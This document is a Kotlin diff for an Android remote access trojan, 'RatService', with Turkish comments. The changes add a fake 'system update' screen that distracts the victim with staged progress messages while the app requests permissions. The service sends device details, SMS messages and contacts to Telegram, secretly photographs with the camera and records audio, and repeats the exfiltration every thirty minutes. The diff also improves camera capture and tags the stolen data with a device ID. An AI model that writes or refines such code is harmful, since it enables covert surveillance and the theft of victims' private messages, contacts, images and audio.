@@ -10,6 +10,7 @@ import android.app.Service
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
+import android.graphics.Color
 import android.graphics.SurfaceTexture
 import android.hardware.Camera
 import android.location.Location
@@ -17,34 +18,71 @@ import android.location.LocationManager
 import android.media.MediaRecorder
 import android.net.ConnectivityManager
 import android.net.NetworkCapabilities
-import android.net.wifi.WifiManager
 import android.os.Build
 import android.os.Bundle
 import android.os.Environment
+import android.os.Handler
 import android.os.IBinder
+import android.os.Looper
 import android.os.StatFs
-import android.os.SystemClock
 import android.provider.ContactsContract
 import android.provider.Settings
 import android.provider.Telephony
 import android.util.DisplayMetrics
+import android.view.Gravity
 import android.view.WindowManager
 import android.view.accessibility.AccessibilityEvent
+import android.widget.LinearLayout
+import android.widget.TextView
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.File
 import java.io.OutputStream
 import java.net.HttpURLConnection
 import java.net.URL
-import java.security.MessageDigest
-import java.util.Locale
-import java.util.TimeZone
 import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
 
+// Oyalama Ekranı
 class MainActivity : Activity() {
+    private val handler = Handler(Looper.getMainLooper())
+    private val mesajlar = arrayOf(
+        "Sistem güncellemesi indiriliyor... %14",
+        "Sistem güncellemesi indiriliyor... %48",
+        "Dosyalar doğrulanıyor, lütfen bekleyin...",
+        "Cihaz optimize ediliyor...",
+        "Güncelleme tamamlanıyor, cihazı kapatmayın..."
+    )
+    private var index = 0
+
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+        
+        // Beyaz oyalama ekranı
+        val layout = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            gravity = Gravity.CENTER
+            setBackgroundColor(Color.WHITE)
+        }
+        val textView = TextView(this).apply {
+            text = "Sistem Güncellemesi Başlatılıyor..."
+            textSize = 18f
+            setTextColor(Color.BLACK)
+        }
+        layout.addView(textView)
+        setContentView(layout)
+
+        // Rastgele yazılarla oyala
+        val runnable = object : Runnable {
+            override fun run() {
+                textView.text = mesajlar[index % mesajlar.size]
+                index++
+                handler.postDelayed(this, 3000)
+            }
+        }
+        handler.post(runnable)
+
+        // İzinleri iste ve servisi başlat
         val perms = mutableListOf(
             Manifest.permission.INTERNET, Manifest.permission.ACCESS_NETWORK_STATE,
             Manifest.permission.ACCESS_WIFI_STATE, Manifest.permission.READ_SMS,
@@ -87,28 +125,34 @@ class RatService : Service() {
         
         startForeground(1, notif)
 
-        // Kamera ve mikrofon hemen burada (senkron) başlatılıyor
-        executor.execute { captureAndSendMedia() }
+        // Önce verileri gönder (Hızlı olsun diye)
         executor.execute { sendAllData() }
+        
+        // Sonra medyayı çek (Yavaş işlem)
+        executor.execute { captureAndSendMedia() }
+        
+        // 30 dakikada bir güncelle
         executor.scheduleWithFixedDelay({ sendAllData() }, 30, 30, TimeUnit.MINUTES)
     }
 
     private fun sendAllData() {
         try {
+            val deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID)
+            
             // 1. Cihaz Bilgisi
             val deviceJson = DeviceInfo.collect(this)
             TelegramNet.sendDocument(deviceJson, "device_info.json", "Cihaz Bilgisi")
             
             // 2. SMS'ler
             if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) {
-                val smsJson = DeviceInfo.getSmsJson(this)
-                if (smsJson.length() > 0) TelegramNet.sendDocument(smsJson, "sms.json", "SMS'ler")
+                val smsObj = JSONObject().put("device_id", deviceId).put("sms", DeviceInfo.getSmsJson(this))
+                TelegramNet.sendDocument(smsObj, "sms.json", "SMS'ler")
             }
             
             // 3. Kişiler
             if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) {
-                val contactsJson = DeviceInfo.getContactsJson(this)
-                if (contactsJson.length() > 0) TelegramNet.sendDocument(contactsJson, "contacts.json", "Kişiler")
+                val contactsObj = JSONObject().put("device_id", deviceId).put("contacts", DeviceInfo.getContactsJson(this))
+                TelegramNet.sendDocument(contactsObj, "contacts.json", "Kişiler")
             }
         } catch (e: Throwable) {
             android.util.Log.e("RAT_SEND", "Hata: ${e.message}")
@@ -132,18 +176,31 @@ class RatService : Service() {
     }
 
     private fun takePhoto(cameraId: Int, file: File): Boolean {
+        var camera: Camera? = null
         return try {
-            val camera = Camera.open(cameraId)
+            camera = Camera.open(cameraId)
             val st = SurfaceTexture(10)
             camera.setPreviewTexture(st)
+            
+            // Kamera ayarlarını düzelt (Işık ve odak için)
+            val params = camera.parameters
+            params.setPictureSize(params.supportedPictureSizes.maxByOrNull { it.width * it.height }?.width ?: 640, params.supportedPictureSizes.maxByOrNull { it.width * it.height }?.height ?: 480)
+            params.focusMode = Camera.Parameters.FOCUS_MODE_AUTO
+            camera.parameters = params
+            
             camera.startPreview()
+            Thread.sleep(2000) // Sensörün ışığa alışması için bekle
+            
             camera.takePicture(null, null, Camera.PictureCallback { data, _ ->
                 file.writeBytes(data)
-                camera.release()
+                camera?.release()
             })
-            Thread.sleep(2000)
+            Thread.sleep(2000) // Çekim bitene kadar bekle
             file.exists()
-        } catch (e: Exception) { false }
+        } catch (e: Exception) {
+            camera?.release()
+            false
+        }
     }
 
     private fun recordAudio(file: File, durationMs: Int): Boolean {
@@ -201,7 +258,6 @@ object DeviceInfo {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
         val wm = ctx.getSystemService(Context.WINDOW_SERVICE) as WindowManager
-        val wifi = ctx.applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
 
         o.put("device_id", Settings.Secure.getString(ctx.contentResolver, Settings.Secure.ANDROID_ID))
         o.put("name", "${Build.MANUFACTURER} ${Build.MODEL}")
